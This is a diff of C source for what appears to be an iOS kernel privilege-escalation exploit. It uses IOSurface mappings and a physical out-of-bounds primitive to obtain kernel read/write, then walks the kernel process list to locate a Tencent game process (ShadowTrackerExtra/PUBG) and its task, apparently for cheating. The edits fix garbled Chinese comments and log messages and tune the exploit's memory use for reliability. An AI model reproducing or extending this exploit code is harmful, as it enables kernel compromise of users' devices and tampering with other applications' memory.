@@ -16,7 +16,7 @@
 #include "surface.h"
 #include "utils.h"
 
-/* 目标游戏进程名关键字（sysctl 枚举时做子串匹配�?*/
+/* 目标游戏进程名关键字（sysctl 枚举时做子串匹配） */
 #ifndef GAME_PROC_HINT
 #define GAME_PROC_HINT "ShadowTrackerExtra"
 #endif
@@ -54,7 +54,11 @@ kern_return_t pe_init(void) {
 
 kern_return_t pe_v1(void) {
     /*
-     * 原实现：0x1000 * 0x10 = 0x10000 �?= 1GB 搜索空间�? �?mapping�?     * 每个 mapping 都会 surface_mlock(128MB) 把物理页钉成 wired�?     * 8 个累�?1GB —�?�?A16(6/8GB) 上会触发 jetsam / 内核内存压力重启�?     * 实测�?1 �?mapping 就能命中 PCB，所以收敛到 1 �?mapping(128MB)�?     */
+     * 原实现：0x1000 * 0x10 = 0x10000 页 = 1GB 搜索空间，8 个 mapping。
+     * 每个 mapping 都会 surface_mlock(128MB) 把物理页钉成 wired，
+     * 8 个累计 1GB —— 在 A16(6/8GB) 上会触发 jetsam / 内核内存压力重启。
+     * 实测第 1 个 mapping 就能命中 PCB，所以收敛到 1 个 mapping(128MB)。
+     */
     uint64_t n_of_total_search_mapping_pages = 0x2000;
     // if (g_ctx.is_a18_devices) {
     //     n_of_total_search_mapping_pages = 0x10 * 0x10;
@@ -116,7 +120,7 @@ kern_return_t pe_v1(void) {
             free(write_buffer);
             return KERN_FAILURE;
         }
-        LOG_K("pe_v1: �?%d/%d 轮物�?OOB 尝试", round + 1, max_rounds);
+        LOG_K("pe_v1: 第 %d/%d 轮物理 OOB 尝试", round + 1, max_rounds);
         // again, only for A18
         /*
         if (g_ctx.is_a18_devices) {
@@ -227,8 +231,9 @@ kern_return_t pe_v1(void) {
             // unless when we never find target, this would
             // help with memory pressure?
             // surface_munlock(search_mapping_address);
-            // 失败路径释放 IOSurface 引用，让系统有机会回�?wired 页，
-            // 避免多个 mapping �?mlock 累积把整机内存压�?            if (!success) {
+            // 失败路径释放 IOSurface 引用，让系统有机会回收 wired 页，
+            // 避免多个 mapping 的 mlock 累积把整机内存压垮
+            if (!success) {
                 surface_munlock(search_mapping_address);
             }
 
@@ -269,7 +274,7 @@ kern_return_t pe_v1(void) {
         /* 本轮没成功：如果物理 OOB 已被判死，就别再重来一轮了 */
         if (!KRW_ALIVE() ||
             atomic_load_explicit(&g_ctx.shared->give_up, memory_order_acquire)) {
-            LOG_K("pe_v1: 物理 OOB 判定不可用（kr=%llu 失败 %llu 次），停止重�?,
+            LOG_K("pe_v1: 物理 OOB 判定不可用（kr=%llu 失败 %llu 次），停止重试",
                   (unsigned long long)atomic_load_explicit(&g_ctx.shared->last_kr, memory_order_relaxed),
                   (unsigned long long)atomic_load_explicit(&g_ctx.shared->fail_count, memory_order_relaxed));
             free(read_buffer);
@@ -392,33 +397,33 @@ int clearsword_run(void) {
 
     // NOTE:
     // This is not part of the original exploit
-    /* ===== 物理 OOB 阶段结束，socket KRW 已永久加固，后续全部走指针追�?===== */
+    /* ===== 物理 OOB 阶段结束，socket KRW 已永久加固，后续全部走指针追踪 ===== */
     g_ctx.krw_ready = true;
-    LOG_K("krw_ready=1，物�?OOB 不再是必需路径");
+    LOG_K("krw_ready=1，物理 OOB 不再是必需路径");
 
     uint64_t self_proc = proc_find_self();
     LOG_K("self_proc: %#llx", (unsigned long long)self_proc);
     g_ctx.self_proc = self_proc;
     if (!self_proc) {
-        LOG_ERR("拿不�?self_proc，停�?);
+        LOG_ERR("拿不到 self_proc，停止");
         ret = -1;
         goto cleanup;
     }
 
-    /* 安全诊断：只 dump �?0x40�? 项，足够确认 p_ro），避免长输出淹没后续进�?*/
+    /* 安全诊断：只 dump 前 0x40（8 项，足够确认 p_ro），避免长输出淹没后续进度 */
     proc_dump_header(self_proc, 0x40);
-    LOG_K("dump 完成，进�?proc_task 阶段");
+    LOG_K("dump 完成，进入 proc_task 阶段");
 
     uint64_t self_task = proc_task(self_proc);
     LOG_K("self_task: %#llx", (unsigned long long)self_task);
     g_ctx.self_task = self_task;
     if (!self_task) {
-        LOG_ERR("拿不�?self_task（p_ro 偏移需按上面的 dump 修正），先停在这�?);
+        LOG_ERR("拿不到 self_task（p_ro 偏移需按上面的 dump 修正），先停在这里");
         ret = -1;
         goto cleanup;
     }
 
-    /* 使用公开 offset 表里�?p_pid=0x60 / p_list.le_next=0x0，不再做危险的放射式探测 */
+    /* 使用公开 offset 表里的 p_pid=0x60 / p_list.le_next=0x0，不再做危险的放射式探测 */
     LOG_K("proc 布局: p_list=0x%llx p_pid=0x%llx p_ro=0x%llx ro_task=0x%llx task_map=0x%llx",
           (unsigned long long)g_ctx.offsets.proc_p_list,
           (unsigned long long)g_ctx.offsets.proc_p_pid,
@@ -428,7 +433,7 @@ int clearsword_run(void) {
 
     /* ===== 找目标游戏进程：遍历内核 proc 链表（sysctl 在沙盒里会被拒） ===== */
     {
-        /* 多关键字兜底：和平精英国�?国际版、以及腾讯系命名 */
+        /* 多关键字兜底：和平精英国服/国际版、以及腾讯系命名 */
         static const char *hints[] = {
             "ShadowTrackerExtra", "ShadowTracker", "Shadow",
             "PUBG", "tmgp", "tencent", "Tencent", "game"
@@ -445,7 +450,7 @@ int clearsword_run(void) {
         }
 
         if (game_proc) {
-            LOG_K("匹配关键�? '%s'", matched_hint ? matched_hint : "?");
+            LOG_K("匹配关键字: '%s'", matched_hint ? matched_hint : "?");
             g_ctx.target_proc = game_proc;
             uint64_t game_task = proc_task(game_proc);
             g_ctx.target_task = game_task;
